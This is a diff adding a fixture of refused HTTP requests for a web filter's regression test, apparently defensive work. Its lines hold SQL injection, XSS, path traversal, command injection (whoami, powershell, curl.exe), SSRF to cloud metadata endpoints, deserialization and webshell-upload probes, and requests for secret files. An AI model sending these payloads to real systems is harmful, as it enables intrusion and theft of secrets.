@@ -1,0 +1,619 @@
+# Requests the rule part refuses and must go on refusing, for
+# internal/frontdoor/refused_test.go. The format is that of indicators.txt:
+#   label <TAB> METHOD target <TAB> Header: value ... <TAB> BODY <bytes>
+# The label is the rule that refused the request when the line was recorded;
+# any rule may refuse it later. After the rule, "!upper", "!twice", "!run"
+# and "!comment" name the spellings of the query and the form body in which
+# the line was not refused when recorded (the test says what each is).
+# Inert fixture values only. The lines of indicators.txt and folded.txt are
+# here too, so a change to those files does not move this floor.
+sqli.union-select-query	GET /products?id=1+union+select+null,null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.tautology-number-query !twice	GET /products?id=1%2527%2520or%25201%253D1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.tautology-quoted-body	POST /api/v1/login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"user":"x' OR '1'='1","pin":"0"}
+traversal.dotdot-slash-path	GET /static/..%252f..%252fetc/passwd	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dotdot-segment-slash-query	GET /view?file=..%2F..%2Fnotes.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.lfi-php-wrapper-query	GET /page?template=php://filter	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssi.echo-body	POST /guestbook	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY name=test&comment=%3C%21--%23echo+var%3D%22DATE_LOCAL%22+--%3E
+ssi.include-query	GET /page?title=<!--%23include+virtual=%22/footer.html%22+-->	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.probe-curly-open-query	GET /greet?name={{7*7}}	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.probe-dollar-body	POST /api/v1/preview	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"name":"${7*7}"}
+cmdi.semi-uname-query	GET /tools/lookup?host=example.org;uname+-a	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.pipe-sp-whoami-body	POST /api/v1/convert	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"file":"a.txt | whoami"}
+ssrf.scheme-file-body	POST /api/v1/import	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/xml	BODY <?xml version="1.0"?><!DOCTYPE d [<!ENTITY % p SYSTEM "file:///dev/null">]><d/>
+rfi.value-http-digit-1-query	GET /fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssrf.local-host	POST /api/v1/webhooks	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODYESC {"url":"gopher:\\/\\/localhost:0\\/"}
+xss.close-tag-query	GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.event-onerror-body	POST /comments	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY text=%3Cimg+src%3Dx+onerror%3Dvoid(0)%3E
+scanner.sqlmap-ua	GET /	User-Agent: sqlmap/1.8#stable (https://sqlmap.org)
+scanner.nikto-ua	GET /index.php	User-Agent: Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:Port Check)
+secretfile.dotenv-path	GET /.env	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.git-path	GET /.git/config	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.php-bak-path	GET /wp-config.php.bak	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+nosql.key-ne-body	POST /api/v1/login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"user":"fixture","pin":{"$ne":null}}
+nosql.bracket-gt-query	GET /api/items?price[$gt]=0	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+nosql.bracket-regex-body	POST /login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY user=fixture&pin%5B%24regex%5D=.
+nosql.key-where-query	GET /api/items?filter=%7B%22%24where%22%3A%22true%22%7D	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ldap.close-uid-query	GET /directory/search?user=fixture*)(uid=*	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ldap.close-open-or-body	POST /login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY username=fixture%29%28%7C%28cn%3D*&password=x
+sqli.quoted-equals-query	GET /catalog?name=x'+or+''='	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xpath.count-root-body	POST /catalog/search	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY q=x%27+or+count%28%2F*%29%3D1+or+%27a%27%3D%27b
+xpath.name-root-query	GET /catalog?id=1+and+string-length(name(/*[1]))=4	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+rfi.include-http-query	GET /index.php?include=http://files.fixture.example/note.txt?	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+rfi.value-https-digit-1-query	GET /view?doc=https://192.0.2.10/note.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+rfi.mosconfig-path-query	GET /index.php?mosConfig_absolute_path=ftp://files.fixture.example/	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+rfi.scheme-data-body	POST /settings/theme	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY theme=data%3A%2F%2Ftext%2Fplain%2Cfixture
+deser.java-base64-object-body	POST /api/v1/session	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY state=rO0ABXNyAAdGaXh0dXJl
+deser.java-stream-magic-body	POST /invoker/fixture	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-java-serialized-object	BODYESC \xac\xed\x00\x05sr\x00\x07Fixture
+deser.php-object-0-query	GET /profile?data=O:7:%22Fixture%22:0:{}	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+deser.dotnet-objectdataprovider-body	POST /api/v1/orders	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework"}
+deser.dotnet-binaryformatter-body	POST /Orders/Edit.aspx	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY state=AAEAAAD%2F%2F%2F%2F%2FAQAAAAAAAAA%3D
+deser.yaml-python-object-body	POST /api/v1/config	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/yaml	BODY thing: !!python/object:fixture.Thing {}
+webshell.php-open-tag-body	POST /media/upload	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="fixture.php"\r\nContent-Type: application/octet-stream\r\n\r\n<?php /* fixture: does nothing */ ?>\r\n--fixture-boundary-01--\r\n
+webshell.upload-php-jpg-body	POST /account/avatar	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="avatar.php.jpg"\r\nContent-Type: image/jpeg\r\n\r\nGIF89a\x01\x00\x01\x00\x80\x00\x00\xff\xff\xff\x00\x00\x00;\r\n--fixture-boundary-01--\r\n
+webshell.page-directive-body	POST /media/upload	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="fixture.jsp"\r\nContent-Type: text/plain\r\n\r\n<%@ page contentType="text/plain" %>fixture\r\n--fixture-boundary-01--\r\n
+webshell.name-c99-path	GET /uploads/c99.php	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+webshell.name-cmd-asp-path	GET /images/cmd.aspx?x=1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+webshell.php-eval-input-query	GET /search?q=eval($_fixture	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.semi-id-end	GET /tools/lookup?host=example.org%3Bid	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.pipe-id-amp-query	GET /tools/lookup?host=example.org|id&format=txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.paren-sleep-query	GET /products?id=1%27+and+(select+*+from+(select(sleep(0)))a)--	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+scanner.trace-method	TRACE /	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.address-chain	GET /tools/lookup?host=example.org%26whoami	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26ipconfig
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26+net+user&format=txt
+cmdi.address-chain	GET /tools/lookup?host=example.org%26set	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.pipe-systeminfo-query	GET /tools/lookup?host=example.org%7Csysteminfo	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26dir+C%3A%5C
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26type+notes.txt
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26findstr+%2Fs+word+*.txt
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26curl.exe+-s+http%3A%2F%2Fwww.fixture.example%2F
+cmdi.address-chain	GET /tools/lookup?host=example.org%26+powershell+-nop	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.value-usr-query	GET /view?file=/usr/share/doc/readme.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.value-drive-c-backslash-query	GET /view?file=C:%5CUsers%5CPublic%5Cnotes.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dots-four-slash-path	GET /static/....//....//notes.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.pipe-sleep-sp-query	GET /products?id=1%7Csleep+(1)	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.subselect-count-query	GET /products?id=1+and+(select+count(*)+from+items)>0	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.probe-curly-open-query	GET /greet?name={{7*7*7}}	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.value-drive-e-backslash-query	GET /files/get?name=E:%5Cbackup%5Csite.zip	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.value-env-windir-query	GET /files/get?name=%25windir%25%5Cwin.ini	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.value-dev-shm-query	GET /files/get?name=/dev/shm/fixture	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.web-config-query	GET /files/get?name=web.config	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.anchor-href-query	GET /welcome?note=%3Ca%20href%3Dhttps%3A%2F%2Fother.example%2F%3Efixture%3C%2Fa%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.close-tag-query	GET /welcome?note=%3Cstyle%3Ebody%7Bcolor%3Ared%7D%3C%2Fstyle%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.java-forname-quote-query	GET /calc?expr=''.getClass().forName('demo.Name')	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.spel-type-java-query	GET /calc?expr=T(java.lang.Math).max(2,3)	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dotdot-segment-slash-query	GET /view?file=/var/../notes.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dotdot-segment-backslash-query	GET /view?file=data%5C..%5Cnotes.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.quoted-equals-query	GET /items?name=x'+AND+'1'='1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.quote-and-subselect-query	GET /items?name=x'+and+(select+1)=1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.attr-break-quote-query	GET /login?msg=%22'><x-probe>	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.java-getclass-call-body	POST /api/v1/preview	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"name":"x.getClass().getMethod('size')"}
+sqli.quote-or-true-body	POST /account/login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY user=x'+OR+TRUE+OR+name%3D'y&pass=z
+sqli.dquote-and-false-query	GET /items?name=x%22+and+false+and+%22y	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.block-open-query	GET /hello?name=%7B%25if+x%25%7Dy%7B%25endif%25%7D	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.block-print-body	POST /api/v1/preview	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY name=%7B%25print(x)%25%7D
+xss.entity-script-body	POST /import	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/xml	BODY <?xml version="1.0"?><item><name>&lt;script&gt;x()&lt;/script&gt;</name></item>
+xss.bold-tag-query	GET /login?msg=%3Cb%3Ehello%3C%2Fb%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.h1-tag-query	GET /login?msg=%3Ch1%3Ehello	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dotdot-space-segment-backslash-body	POST /import	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY name=reports%5C..+%5Cnotes.txt
+xxe.system-drive-c-dquote-body	POST /import	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/xml	BODYESC <?xml version="1.0"?><!DOCTYPE item SYSTEM "c:\\data\\item.dtd"><item/>
+ssrf.scheme-jar-query	GET /fetch?url=jar%3Ahttp%3A%2F%2Ffiles.fixture.example%2Fa.jar%21%2F
+ssrf.metadata-name-aws-body	POST /api/v1/webhooks	Content-Type: application/json	BODY {"url":"http://instance-data/latest/"}
+ssrf.scheme-netdoc-query	GET /fetch?url=netdoc%3A%2Fa
+sqli.union-select-query	GET /products?id=1+UnIoN+SeLeCt+null,null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.union-select-query	GET /products?id=1+UNION+SELECT+null,null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.inline-comment-query	GET /products?id=1+union/**/select+null,null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.union-select-query	GET /products?id=1%20uNiOn%2F*x*%2FsElEcT%20null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.union-select-query	GET /products?id=1+union%09%0B++select+null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.union-select-query	GET /products?id=1+/*!50000UnIoN+SeLeCt*/+null	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.union-select-body	POST /search	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY q=1+Union%0D%0A%09SELECT+null
+sqli.union-all-select-body	POST /api/v1/search	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODYESC {"q":"1 UNION /* c */ ALL\\tSelect null"}
+sqli.tautology-quoted-body	POST /api/v1/login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"user":"x' Or  '1'='1","pin":"0"}
+sqli.tautology-number-query	GET /products?id=1%27+OR+1=1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.information-schema-query	GET /products?sort=Information_Schema.tables	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.pg-sleep-query	GET /products?id=1;Select+PG_SLEEP(0)	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.waitfor-delay-body	POST /search	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY q=1;WaitFor++Delay+'0:0:0'
+request.field-name	GET /products?id=1;%09Drop/**/Table+fixture	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.close-tag-query	GET /search?q=%3CScRiPt%3Evoid(0)%3C/sCrIpT%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.script-tag-body	POST /comments	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY text=%3CSCRIPT%3Evoid(0)%3C%2FSCRIPT%3E
+xss.event-onerror-body	POST /comments	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY text=%3Cimg%0Asrc%3Dx%0D%0AOnError%3Dvoid(0)%3E
+secretfile.dotenv-path	GET /.ENV	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.git-path	GET /.Git/config	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.web-inf-path	GET /app/web-inf/web.xml	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.etc-passwd-query	GET /view?file=/ETC/Passwd	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.semi-sp-uname-query	GET /tools/lookup?host=example.org;%09UNAME++-A	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssrf.metadata-google-query	GET /fetch?url=http://Metadata.Google.Internal/	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
